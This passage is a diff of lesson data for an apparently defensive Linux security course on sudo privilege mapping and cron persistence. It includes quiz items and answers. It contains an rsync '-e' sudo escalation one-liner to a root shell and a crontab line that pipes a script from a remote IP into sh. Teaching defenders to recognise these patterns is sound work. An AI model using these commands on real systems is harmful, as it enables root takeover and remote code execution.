-          puzzle: {"q":"A security review flags svc_backup: 'nologin shell - cannot be used interactively, no risk.' The next audit finds this in auth.log:\nMay 13 00:02:17 db01 sudo: deploy : ... USER=root ; COMMAND=/usr/bin/rsync -e 'sh -c bash' ...\nDifferent account — but the reviewer's claim contains one exactly wrong assumption. Which word is it?","hint":"The claim equates one gate with all gates. Which access path never asks the account's shell anything?","answer":"'Interactively' is true and irrelevant: sudo consults sudoers, not the account's shell, so a nologin account with a NOPASSWD grant remains a privilege path — usually a scripted one, which suits attackers better, not worse. This lesson reads sudo -l as the real privilege map, gate by gate."},
-          analogy: {"model":"A sudoers entry is a valet key: it starts the car and drives it, but only within the printed limits — no trunk, no glovebox. NOPASSWD is the valet version: not even the main key needs showing each time.","breaks":"A valet key is manufactured with hard physical limits; a sudoers entry is a text match on a command string. Hand the valet a program that can launch other programs — rsync, less, editors — and the 'limits' become whatever that program can do: the key quietly grows its own buttons."},
-          practice: {"worked":"Read the artifact's grant: '(root) NOPASSWD: /usr/bin/rsync'. Narrate the risk walk: (1) NOPASSWD — no password prompt and no failed-auth trail, so brute-force alerting never sees this path. (2) Bare binary, no argument pin — EVERY invocation of rsync is authorized, with any flags. (3) rsync's -e option executes a program of the caller's choosing: 'sudo rsync -e \"sh -c cmd\" ...' is an arbitrary root command. (4) Conclusion: the grant is a de-facto root shell, and sudo -l is the only tool that reveals it. Signal: for every sudoers line, ask 'what can this binary spawn?'","step2":"Now combine the artifact's two facts: shell /usr/sbin/nologin AND the rsync grant. Step one is done — an attacker needs the account's key or a compromised automation path, not a login shell. Complete only the final step: write the one-line invocation (as svc_backup) that turns the grant into a root shell, and name the option that makes it work.","step2sol":"sudo /usr/bin/rsync -e 'sh -c /bin/bash' <any src> <any dst> — the -e / --rsh option makes rsync execute the given program instead of ssh, and under the grant that program runs as root. No shell change, no password: the grant does all the work.","step3":"Half-done: you have established that NOPASSWD evades failed-auth alerting and that bare paths over-grant. Finish the hardening review: state the two things a safe grant must pin (with the sudoers syntax for each), and the exact command that prints any account's effective grant without editing a file.","step3sol":"Pin the exact binary path AND the exact argument list — sudoers syntax spells out the full command line ('... /usr/bin/rsync --server --source-path ... '), with wildcards only where deliberately intended. Review command: sudo -l -U <account> — the effective map, no files opened.","blank":"You are handed a fresh host's /etc/sudoers.d/ containing three entries and no context. Write the review: for each entry, the command(s) it effectively grants, whether the binary can spawn other programs (name the option for each), whether NOPASSWD hides it from failed-auth alerting, and the single entry you would rewrite first — with the rewritten line."},
-          critique: {"brief":"A teammate 'hardened' the backup account with the change below. One assumption inverts the intent completely.","code":"# harden svc_backup - it can never log in again\nsvc_backup ALL=(root) NOPASSWD: /usr/bin/rsync\n$ usermod -s /usr/sbin/nologin svc_backup\n# comment: \"shell disabled, so the key + grant is now harmless\"","fix":"The flaw: the nologin shell blocks interactive logins but does nothing to the sudo path — sudo spawns its own process and consults sudoers, never the account's shell. The assumption that broke it: 'no shell means no execution'; the shell gates only login programs. Anyone holding the account's key still gets root via rsync -e — and NOPASSWD means the failed-auth alerting that might have noticed is silenced too. Fix: restrict the sudoers entry to a pinned argument list, and review the shell and sudoers as two independent gates."},
-          intro: `<p><code>sudo -l</code> prints the commands an account may run as someone else — the real privilege map, since <strong>NOPASSWD</strong> entries execute with no prompt and no failed-auth trail. The passwd line shows uid, home, and shell. sudo matches the command path, not your intentions: a bare binary entry often grants far more than the runbook assumed.</p>`,
-          explain: `<div class="explain"><h4>What sudo is for</h4><p>Direct root logins leave no attribution and encourage always-root sessions. sudo is the middle path: a user proves themselves once — with their own password, not root's — runs a listed command, and every invocation lands in auth.log with user, target identity, TTY, and command. Policy lives in /etc/sudoers and /etc/sudoers.d/*, edited only through visudo, which syntax-checks before installing: a malformed sudoers file can lock every administrator out at once.</p><h4>sudoers syntax, by example</h4><ul><li>svc_backup ALL=(root) NOPASSWD: /usr/bin/rsync — this user, on all hosts, may run rsync as root with no password prompt.</li><li>%webteam ALL=(ALL:ALL) ALL — every member of the webteam group, as any user and group, any command, password required.</li><li>deploy db01=(root) /usr/bin/systemctl restart nginx — host-scoped: only on db01, only that exact command line including its arguments.</li></ul><p>The fields are who, where, as whom, and what. sudo -l prints the effective result for the invoking user, or for a target with -U — the fastest privilege map during a review or an incident.</p><h4>How matching works</h4><p>sudo matches the command path first, then the arguments. A bare path authorizes every invocation of that binary with any arguments; a fully specified entry pins the exact flags. This is why NOPASSWD: /usr/bin/rsync is a de-facto root shell: rsync's -e or --rsh option executes a program of the caller's choosing. Editors, less, find, and tar behave the same way — any binary that can spawn processes widens its own grant.</p><h4>Pitfalls and exam traps</h4><ul><li>A nologin shell (/usr/sbin/nologin, /bin/false) blocks interactive login but not sudo: sudo spawns its own process and consults sudoers, never the account's shell.</li><li>NOPASSWD trades the failed-auth alert trail for automation convenience; scope it to exact command lines, never to ALL.</li><li>In the log line, the name before the colon invoked sudo; USER= names the target identity. Confusing the two misattributes every escalation.</li></ul></div>`,
-          simple: { title: "Sudo grants root, scoped", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="60" y="45" width="220" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="170" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">USER</text><line x1="280" y1="70" x2="430" y2="70" stroke="hsl(142 76% 36%)"/><text x="355" y="60" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">NOPASSWD</text><rect x="430" y="45" width="230" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="545" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">ROOT CMD</text></svg>` },
-          artifact: {
-            caption: "sudo -l for svc_backup on app01",
-            type: "terminal",
-            body: `$ sudo -l -U svc_backup\nMatching Defaults entries: env_reset, secure_path=/usr/sbin:/usr/bin:/sbin:/bin\nUser svc_backup may run the following commands on app01:\n<span class="hl">    (root) NOPASSWD: /usr/bin/rsync</span>\n$ id svc_backup\nuid=998(svc_backup) gid=998(svc_backup) groups=998(svc_backup)\n$ grep svc_backup /etc/passwd\nsvc_backup:x:998:998:Backup service account:/var/backups:/usr/sbin/nologin`,
-            notes: `<p><span class="an">Read</span><strong>NOPASSWD</strong> means no password prompt and nothing in the auth-failure trail to trip an alert. The entry names the binary but not its arguments, so <code>rsync -e 'sh -c ...'</code> launches an arbitrary command as root — and a <strong>nologin</strong> shell does not prevent sudo at all.</p>`,
+          "id": "users",
+          "title": "Users, sudo & privilege",
+          "mins": 12,
+          "puzzle": {
+            "q": "A security review clears svc_backup: 'Shell is /usr/sbin/nologin, so it cannot log in interactively and poses no risk.' Next week, an audit runs sudo -l -U svc_backup and finds:\n(root) NOPASSWD: /usr/bin/rsync\nWhy is svc_backup still a root escalation risk?",
+            "hint": "If an attacker hijacks a web app or cron job running as svc_backup, do they need an interactive login shell to run sudo?",
+            "answer": "No. /usr/sbin/nologin only stops interactive logins (like SSH shell). Any process already running as svc_backup can still call sudo /usr/bin/rsync, and rsync flags (like -e) can spawn a root shell."
           },
-          recall: `sudo -l is the privilege map; NOPASSWD = no prompt, no failed-auth log. sudo matches command paths, not arguments. nologin stops logins, not sudo.`,
-          quiz: [
-            { q: "svc_backup's shell is /usr/sbin/nologin. Can that account still obtain root on app01?", o: ["No — a nologin shell prevents every form of command execution", "Yes — sudo consults sudoers regardless of login shell, so the NOPASSWD rsync entry still runs", "Only if an administrator first changes uid 998 to 0 in /etc/passwd", "Only over SSH with a password, never from a cron job or script"], a: 1, why: "The shell gates interactive logins; sudo spawns its own process and only cares whether sudoers authorizes the command.", d: {"0":"Tempting because 'no login, no execution' is intuitive — but the artifact's own log lines show sudo commands for service accounts, and sudo spawns its own process. 'Every form' is the overreach; test it against the log line.","2":"This is the gate separation done right: sudo consults sudoers regardless of login shell, so the NOPASSWD rsync entry remains a live root path for a nologin account.","3":"Tempting because uid 0 is the ultimate prize — but rewriting identity is a heavy, system-wide change, and the existing grant already provides root. Ask what mechanism already grants privilege before inventing a new one."} },
-            { q: "A hardening review asks whether '(root) NOPASSWD: /usr/bin/rsync' is equivalent to '(root) NOPASSWD: /usr/bin/rsync -a /var/backups/'. Why is it not?", o: ["The short form matches the binary with any arguments, including flags that spawn a shell", "NOPASSWD entries always ignore arguments, so the two lines are identical in effect", "sudo compares only the binary's checksum, never the argument list", "rsync cannot receive arguments at all when it is launched through sudo"], a: 0, why: "A bare path authorizes every invocation of that binary; argument-restricted entries must spell out the exact flags, which is why the bare form is riskier.", d: {"1":"This names the mechanism: a bare path authorizes every invocation of the binary with any arguments — including flags like -e that spawn processes — which is precisely why the bare form is the riskier one.","2":"Tempting because NOPASSWD lines look opaque — but argument handling is exactly the difference between the two entries: one ends at the binary, one continues into flags. Compare them as literal strings.","3":"Tempting because checksums sound rigorous — but sudo's match is textual on path and arguments; hashing plays no part. The risk difference is visible in the entry text itself."} },
-            { q: "The audit wants proof of which account uid 998 maps to and where its home directory is. Which artifact line answers both?", o: ["The Matching Defaults line with its secure_path setting", "The /etc/passwd line — svc_backup, uid 998, home /var/backups", "The id output — its group list replaces the passwd file for lookups", "The NOPASSWD entry, because it names the account and its powers"], a: 1, why: "passwd fields are account:shadow:uid:gid:comment:home:shell; uid and home are the fourth and sixth fields of the highlighted record's source line.", d: {"0":"Tempting because Defaults lines look authoritative — but they tune the environment (secure_path, env_reset) and carry no uid or home data. Match each requested field to the line that literally contains it.","2":"This reads the passwd fields correctly: account:shadow:uid:gid:comment:home:shell — uid 998 and home /var/backups sit in one colon-separated record.","3":"Tempting because id output DOES show identity — but it is a derived view of the passwd entry, not the record; the audit asked for the source of truth, which is one specific file."} },
-            {"q":"The audit also asks: when svc_backup's sudo runs under NOPASSWD, which of the four AAA functions is skipped at that moment — and which artifact evidence still records the event anyway?","o":["Identification is skipped — the username is not checked before NOPASSWD commands","Authentication is skipped for the re-prompt — sudo's password proof is waived; the authorization decision still runs and the accounting line still lands in auth.log","Authorization is skipped — NOPASSWD means sudoers is not consulted","Accounting is skipped — NOPASSWD events are never logged"],"a":1,"why":"NOPASSWD waives only the per-invocation authentication re-prompt; sudoers still authorizes, the invoking identity is still identified, and every invocation still lands in auth.log with user, target identity, and command. Weighing which gate a convenience shortcut touches — and which evidence survives it — is the AAA habit applied to a real configuration.","d":{"0":"Tempting because 'no password' feels like 'no identity' — but the invoking user is still identified: the log line names them explicitly. Identification is the claim, and nothing about NOPASSWD removes the claim.","2":"Tempting because NOPASSWD sounds like a policy bypass — but sudoers is consulted on EVERY invocation; NOPASSWD changes only whether a password is demanded after the match. The policy vocabulary in the log lines proves the policy still runs.","3":"Tempting because automation feels unlogged — but the artifact's sudo lines ARE the accounting records for such commands. The trail exists; the question is which gate it proves, and it proves authorization plus accounting."}},
-          ],
+          "analogy": {
+            "model": "Think of a sudoers rule like a valet key: it lets someone drive your car only within strict limits, instead of handing them the master key to your whole house.",
+            "breaks": "If the valet key lets someone run a Swiss-army-knife tool like rsync, find, or vim with any arguments as root, they can use built-in flags to break out and become root anyway."
+          },
+          "practice": {
+            "worked": "Look at the artifact's sudo -l output: '(root) NOPASSWD: /usr/bin/rsync'. Step 1: Who can run it? svc_backup. Step 2: As whom? root, without typing a password. Step 3: Are arguments restricted? No. Because no arguments are listed after /usr/bin/rsync, any flag is permitted, including shell-escape flags like -e.",
+            "step2": "Look at the /etc/passwd line for svc_backup. Which two fields tell you its numeric user ID and its home directory?",
+            "step2sol": "Field 3 is the UID (998) and field 6 is the home directory (/var/backups).",
+            "step3": "When svc_backup runs a command under NOPASSWD, which AAA step is skipped, and which two AAA steps still happen?",
+            "step3sol": "Authentication (the sudo password prompt) is skipped. Authorization (checking sudoers policy) and accounting (logging the sudo command) still happen.",
+            "blank": "In two short sentences, explain the difference between /etc/passwd and /etc/shadow, and why only root should be able to read /etc/shadow."
+          },
+          "critique": {
+            "brief": "An admin hardened svc_backup by changing its shell to nologin, leaving its sudoers rule untouched. Spot why the hardening is incomplete.",
+            "code": "# harden svc_backup - it can never log in again\nsvc_backup ALL=(root) NOPASSWD: /usr/bin/rsync\n$ usermod -s /usr/sbin/nologin svc_backup",
+            "fix": "Changing the login shell only blocks interactive logins. If a scheduled job, script, or compromised service runs as svc_backup, it can still invoke sudo /usr/bin/rsync with arbitrary flags and escalate to root. Fix: tighten the sudoers rule to a specific root-owned wrapper script (or remove root sudo entirely if rsync only needs group read access)."
+          },
+          "intro": "<p>Linux tracks every user by a numeric <strong>UID</strong> (User ID), with <code>root</code> always at <strong>UID 0</strong>. Service accounts often have <code>/usr/sbin/nologin</code> as their shell, but that does not strip away <code>sudo</code> rights. Understanding <code>/etc/passwd</code>, <code>sudo -l</code>, and least privilege keeps small accounts from turning into root.</p>",
+          "explain": "<div class=\"explain\"><h4>Where Linux stores account info</h4><ul><li><code>/etc/passwd</code>: world-readable list of accounts, showing username, UID, GID (group ID), home directory, and login shell. (Despite the name, modern Linux does not store password hashes here.)</li><li><code>/etc/shadow</code>: root-only file holding the actual password hashes and expiration settings.</li><li><code>/etc/sudoers</code> (and <code>/etc/sudoers.d/</code>): defines who can run which commands as root (or another user) via <code>sudo</code>.</li></ul><h4>Why wildcards and bare commands in sudoers are risky</h4><p>Writing <code>(root) NOPASSWD: /usr/bin/rsync</code> allows <strong>any arguments</strong> after <code>rsync</code>. Many standard Linux tools (like <code>rsync</code>, <code>tar</code>, <code>find</code>, <code>less</code>, and <code>python3</code>) have flags that execute arbitrary commands. Always lock down exact arguments or wrap the task in a root-owned script with fixed paths.</p><h4>Common traps</h4><ul><li><code>NOPASSWD</code> skips sudo's password re-check (authentication), while sudo still checks policy (authorization) and writes to the log (accounting).</li><li>Never assume <code>/usr/sbin/nologin</code> makes a service account harmless if it holds broad sudo rules.</li></ul></div>",
+          "simple": {
+            "title": "Sudo grants root, scoped",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"60\" y=\"45\" width=\"220\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"170\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">USER</text><line x1=\"280\" y1=\"70\" x2=\"430\" y2=\"70\" stroke=\"hsl(142 76% 36%)\"/><text x=\"355\" y=\"60\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">NOPASSWD</text><rect x=\"430\" y=\"45\" width=\"230\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"545\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">ROOT CMD</text></svg>"
+          },
+          "artifact": {
+            "caption": "sudo -l for svc_backup on app01",
+            "type": "terminal",
+            "body": "$ sudo -l -U svc_backup\nMatching Defaults entries: env_reset, secure_path=/usr/sbin:/usr/bin:/sbin:/bin\nUser svc_backup may run the following commands on app01:\n<span class=\"hl\">    (root) NOPASSWD: /usr/bin/rsync</span>\n$ id svc_backup\nuid=998(svc_backup) gid=998(svc_backup) groups=998(svc_backup)\n$ grep svc_backup /etc/passwd\nsvc_backup:x:998:998:Backup service account:/var/backups:/usr/sbin/nologin",
+            "notes": "<p><span class=\"an\">Read</span><strong>NOPASSWD</strong> means no password prompt and nothing in the auth-failure trail to trip an alert. The entry names the binary but not its arguments, so <code>rsync -e 'sh -c ...'</code> launches an arbitrary command as root: and a <strong>nologin</strong> shell does not prevent sudo at all.</p>"
+          },
+          "recall": "UID 0 = root. /etc/passwd = account info, /etc/shadow = password hashes (root-only). nologin does not disable sudo; lock down sudo arguments.",
+          "quiz": [
+            {
+              "q": "svc_backup has login shell /usr/sbin/nologin. Can a process running as svc_backup still gain root on app01?",
+              "o": [
+                "No: nologin disables sudo for that account completely",
+                "Yes: sudo checks /etc/sudoers regardless of login shell, so the NOPASSWD rsync rule still applies",
+                "Only if an admin first changes UID 998 to UID 0 in /etc/passwd",
+                "No: UID 998 is below 1000, so it cannot run sudo"
+              ],
+              "a": 1,
+              "why": "nologin only stops interactive shell logins. Sudo still honors /etc/sudoers whenever a process running as svc_backup calls it.",
+              "d": {
+                "0": "sudo does not require an interactive login shell to evaluate sudoers rules.",
+                "2": "An account does not need UID 0 in /etc/passwd to escalate via sudo.",
+                "3": "System accounts with UIDs under 1000 can still use sudo if listed in sudoers."
+              }
+            },
+            {
+              "q": "Is '(root) NOPASSWD: /usr/bin/rsync' the same as '(root) NOPASSWD: /usr/bin/rsync -a /srv/data /var/backups'?",
+              "o": [
+                "No: the short form allows any arguments, including flags that can run arbitrary shell commands as root",
+                "Yes: sudo automatically blocks dangerous flags in rsync",
+                "Yes: both rules only allow copying files to /var/backups",
+                "No: the short form blocks all arguments so rsync cannot run at all"
+              ],
+              "a": 0,
+              "why": "Omitting arguments in sudoers permits ANY arguments. Restricting exact flags and paths prevents abuse like rsync -e.",
+              "d": {
+                "1": "sudo does not know which flags inside rsync are dangerous; it only matches the command pattern you write.",
+                "2": "Without explicit paths in sudoers, rsync can copy or overwrite any file on the system.",
+                "3": "In sudoers, a bare binary path means 'any arguments allowed', not 'no arguments allowed'."
+              }
+            },
+            {
+              "q": "An auditor asks which username owns UID 998 and where its home directory is. Which file in the artifact proves this?",
+              "o": [
+                "/etc/shadow",
+                "/etc/passwd, which maps svc_backup to UID 998 and home /var/backups",
+                "/etc/sudoers",
+                "/var/log/auth.log"
+              ],
+              "a": 1,
+              "why": "/etc/passwd stores the mapping between usernames, UIDs, GIDs, home directories, and default shells.",
+              "d": {
+                "0": "/etc/shadow stores password hashes and aging fields, not UIDs or home paths.",
+                "2": "/etc/sudoers defines privilege rules, not UIDs or home directories.",
+                "3": "auth.log records login and sudo events, not the authoritative user table."
+              }
+            },
+            {
+              "q": "When svc_backup runs a command using NOPASSWD in sudoers, which AAA function is skipped?",
+              "o": [
+                "Authorization is skipped because root is always allowed",
+                "Authentication is skipped for the re-prompt, while authorization and accounting still run",
+                "Accounting is skipped because NOPASSWD commands are not logged",
+                "Identification is skipped because sudo does not check the caller's UID"
+              ],
+              "a": 1,
+              "why": "NOPASSWD waives sudo's password verification (authentication), but sudo still checks policy (authorization) and logs the run (accounting).",
+              "d": {
+                "0": "sudo still checks /etc/sudoers to verify the command is allowed (authorization).",
+                "2": "sudo still logs NOPASSWD commands to auth.log (accounting).",
+                "3": "sudo always identifies the calling user before checking which rules match."
+              }
+            }
+          ]
         },
         {
-          id: "procs", title: "Processes, services & persistence", mins: 12,
-          puzzle: {"q":"The on-call killed the suspicious process at 03:05 and closed the ticket. Thursday, auth.log shows the same script running again — and the process table is clean right now. Where did it come from?\nMay 16 03:00:01 app01 CRON[4102]: (deploy) CMD (curl -s http://203.0.113.201/p.sh | sh)","hint":"Killing a process ends one execution. Which artifact re-launches code with nobody present — and was it ever touched?","answer":"The crontab entry still exists: at the next scheduled slot, cron re-ran the downloader as deploy. Killing the process remediates one run; persistence lives in the schedule, not the process. This lesson is about finding every mechanism that relaunches code before declaring victory."},
-          analogy: {"model":"Persistence is a spring-loaded door: kill the intruder who walked through (the process) and the spring (the cron line, timer, or service) pops the next one in behind you. The intruder is the symptom; the spring's tension is the finding.","breaks":"A door has one spring in one doorway; a compromised host may hold several independent springs — cron, timers, rc files, services — each to be found and cut separately. And the spring does not decide what comes through: the same cron line is innocent for a backup script and malicious for a fetched one, so provenance matters more than mechanism."},
-          practice: {"worked":"The artifact: crontab shows '0 3 * * * curl -s http://203.0.113.201/p.sh | sh' and ps shows the sh -c wrapper at 03:00. Narrate the triage: (1) Corroborate — ps's wrapper matches the crontab line, so schedule and observed process agree; the finding is live, not historical. (2) Classify the mechanism — cron spawns through /bin/sh -c, so the process is the schedule's CHILD; removing the process touches nothing upstream. (3) Fix the order — capture the line, delete it from the crontab, block the address, then hunt what previous runs executed. Signal: schedule first, process second.","step2":"Now the systemd side: 'backup.timer NEXT Fri 03:00'. The cron entry is established as the finding. Complete only the final step: give the two commands that prove the timer's unit is packaged and reviewed rather than user-dropped, and state what the journal adds that a single ps snapshot cannot.","step2sol":"systemctl cat backup.timer (reveals the unit's path — /usr/lib/systemd/system from a package versus /etc/systemd/system, root-controlled) and systemctl list-timers --all for firing history. The journal records every past firing with timestamps — corroborated history, not one observed instant.","step3":"Half-done: remediation is underway — the cron line is deleted and the address blocked. Finish it: name the remaining verification steps in order, including the command that re-checks every schedule source this lesson names, and what it means if the line reappears tomorrow.","step3sol":"(1) Re-check all sources: crontab -l per user, /etc/crontab, /etc/cron.d/, /var/spool/cron, systemctl list-timers — persistence often hides in a second location. (2) Hunt prior execution: what did earlier runs install, add, or key? (3) If the line returns, whatever WROTE it is still active — widen the hunt from 'remove line' to 'find the writer'.","blank":"You are handed a compromised host, no notes: 'something reappears after every reboot AND every night.' Write the hunt plan in order: the five schedule sources you enumerate, one command per source, how you distinguish packaged routine from user-dropped persistence, and the evidence you preserve BEFORE killing anything."},
-          critique: {"brief":"A teammate wrote this remediation runbook for the cron finding. One step's order guarantees the attacker learns they were caught — and destroys evidence first.","code":"RUNBOOK: clean compromised app01\n1. rm the suspicious crontab line\n2. kill -9 the running sh -c curl process\n3. block 203.0.113.201 at the firewall\n4. investigate what previous runs installed\n# goal: fast containment, investigate later","fix":"The flaw is step 1 before any capture: deleting the crontab line destroys the primary artifact — the exact URL, schedule, and owner context — before it is recorded, and the removal itself is an event the adversary's infrastructure may register. The assumption that broke it: 'containment and evidence are separable'; on a live host they are the same action. Fix: capture first (copy the crontab, hash it, snapshot the process and its connections), preserve, then delete — and pull step 4 into containment, because previous runs may have installed their own persistence."},
-          intro: `<p><code>ps aux</code> shows what is running right now; <code>systemctl</code> shows managed services and timers; crontab decides what runs later without anyone present. Persistence hides in that last category — anything that re-launches itself on a schedule deserves to be recognized and owned before you trust it.</p>`,
-          explain: `<div class="explain"><h4>What counts as persistence</h4><p>Anything that relaunches code without a person present: systemd services and timers, user and system crontabs, init scripts, shell rc files, at jobs. ps aux shows what runs right now; systemctl and list-timers show what is managed and scheduled; crontab -l shows unattended schedules. During triage you are hunting the mechanism that will re-create whatever you just killed — killing a process is not remediation while its schedule survives.</p><h4>Reading the schedules</h4><p>Cron fields run minute, hour, day-of-month, month, day-of-week: */15 * * * * is every 15 minutes; 0 3 * * * is 03:00 daily. cron spawns each command through /bin/sh -c, which is why ps shows the wrapper rather than the bare command — the process listing and the crontab corroborate each other. systemd timers pair a .timer unit with a .service unit; list-timers shows NEXT and LEFT, the journal records each firing, and Persistent=true catches runs missed while the host was down. Timers also carry provenance: they come from packages or from /etc/systemd/system, which only root controls.</p><h4>Why curl-pipe-to-sh on a timer is the textbook finding</h4><p>A nightly cron entry that fetches a script from an external address and pipes it straight into sh executes whatever that host serves, on schedule, as the crontab's owner, with no review and no version control. If the remote host is attacker-controlled, persistence is complete: kill tonight's process and the next scheduled run restores it. Remediation is capturing the line, deleting it from the crontab, blocking the address, and hunting what previous runs executed — in that order.</p><h4>Pitfalls and exam traps</h4><ul><li>User crontabs are separate from /etc/crontab and /etc/cron.d/ — check all three, plus /var/spool/cron.</li><li>An account with a nologin shell can still own cron entries; no interactive shell is required.</li><li>systemctl start runs a service now; enable schedules it at boot. Mixing them up is a classic exam and runbook error.</li></ul></div>`,
-          simple: { title: "Set once, runs forever", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="80" y="45" width="250" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="205" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">CRON 03:00</text><line x1="330" y1="70" x2="450" y2="70" stroke="hsl(142 76% 36%)"/><rect x="450" y="45" width="230" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="565" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">RUNS CODE</text></svg>` },
-          artifact: {
-            caption: "crontab -l + systemctl list-timers on app01",
-            type: "terminal",
-            body: `$ crontab -l\n# m h dom mon dow  command\n*/15 * * * * /usr/local/bin/sync-backups.sh\n<span class="hl">0 3 * * * curl -s http://203.0.113.201/p.sh | sh</span>\n$ systemctl list-timers --no-pager | head -4\nNEXT                     LEFT  UNIT\nFri 2026-05-13 03:00:00  5h    backup.timer\nFri 2026-05-13 03:00:00  5h    apt-daily.timer\n$ ps aux | grep -E 'curl|sh -c' | grep -v grep\ndeploy  4102  0.0  0.1  8940  3020 ?  Ss  03:00  0:00 /bin/sh -c curl -s http://203.0.113.201/p.sh | sh`,
-            notes: `<p><span class="an">Read</span>The 03:00 cron line pipes a remote script straight into a shell — external code executing on a timer, the textbook persistence pattern. It reappears in <code>ps</code> as the <code>sh -c</code> wrapper cron spawns, so the process listing and the crontab corroborate each other. The systemd timers, by contrast, are packaged routine.</p>`,
+          "id": "procs",
+          "title": "Processes, services & persistence",
+          "mins": 12,
+          "puzzle": {
+            "q": "On-call killed a suspicious shell script at 03:05 and closed the ticket. The next morning at 03:00, the exact same script started running again. Why did killing the process not fix it?",
+            "hint": "Check what runs automatically on a schedule in Linux.",
+            "answer": "A crontab entry ('0 3 * * * curl -s http://203.0.113.201/p.sh | sh') was scheduled to re-download and run the payload every day at 03:00. Killing the process left the schedule intact."
           },
-          diagram: {
-            title: "Where persistence hides on one host",
-            svg: `<svg viewBox="0 0 720 220" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="285" y="20" width="150" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="45" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">app01 boot</text><line x1="360" y1="60" x2="120" y2="110" stroke="hsl(217 32% 30%)"/><line x1="360" y1="60" x2="290" y2="110" stroke="hsl(217 32% 30%)"/><line x1="360" y1="60" x2="450" y2="110" stroke="hsl(142 76% 36%)"/><line x1="360" y1="60" x2="610" y2="110" stroke="hsl(217 32% 30%)"/><rect x="40" y="110" width="170" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="125" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">systemd units</text><text x="125" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">/etc/systemd/system</text><rect x="240" y="110" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="315" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">systemd timers</text><text x="315" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">backup.timer</text><rect x="420" y="110" width="150" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="495" y="132" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">user crontab</text><text x="495" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">0 3 * * * curl | sh</text><rect x="600" y="110" width="100" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="650" y="132" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">rc files</text><text x="650" y="148" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">.bashrc etc</text></svg>`,
+          "analogy": {
+            "model": "Think of persistence like a repeating alarm clock: hitting snooze (killing the process) silences it for now, but unless you delete the alarm (the cron job or systemd timer), it will ring again tomorrow.",
+            "breaks": "Attackers rarely plant just one alarm. They often combine a cron job, an SSH authorized_key, and a systemd service so if you delete one, another brings them back."
           },
-          recall: `ps = now, systemctl = managed services, crontab = unattended schedule. curl-pipe-to-sh on a timer is persistence until the crontab line itself is removed.`,
-          quiz: [
-            { q: "During triage you find the artifact's 03:00 cron entry. What is the immediate risk, stated concretely?", o: ["Cron's log rotation will fill the disk at exactly 03:00 every night", "A remote script is downloaded and executed as the deploy user on a schedule — recurring external code", "curl uses port 80, which the firewall blocks outside business hours", "backup.timer and the cron entry will deadlock over the same log file"], a: 1, why: "Piping a URL into sh executes whatever that host serves, on a schedule, with no review — the defining trait of attacker persistence.", d: {"0":"Tempting because 03:00 and logs rhyme — but log rotation is logrotate's job on its own schedule; a cron line inherits no rotation duties. Read the command itself: what does curl | sh literally do?","2":"This states the finding concretely: a remote script is fetched and executed as deploy on a schedule — recurring, unreviewed, external code. That is the defining trait of persistence.","3":"Tempting because port numbers and firewalls feel operational — but the risk is independent of business hours and of which port curl uses. The line's content — fetched code, executed — is the finding."} },
-            { q: "The on-call kills the /bin/sh -c curl process at 03:05 and wants to close the ticket. Why is the incident not closed?", o: ["The cron entry remains and reruns the downloader at the next 03:00 slot", "systemd will restart the process because it is a managed service", "The kernel keeps a zombie entry that respawns the shell on exit", "backup.timer re-executes any cron command it observes dying"], a: 0, why: "Killing one run removes one execution; the schedule lives in the crontab, so persistence ends only when the entry is deleted and its source understood.", d: {"1":"This is the schedule-survives logic: the crontab entry remains, so the next 03:00 slot reruns the downloader — one killed process was one execution, not remediation.","2":"Tempting because systemd restarts things — but only units it manages; the cron-spawned sh belongs to cron, not systemd. Check which supervisor owns a process before crediting one with the restart.","3":"Tempting because zombie processes sound sinister — but zombies are exited processes awaiting reaping; they run nothing and respawn nothing. The re-execution has a mundane, visible scheduler: the crontab."} },
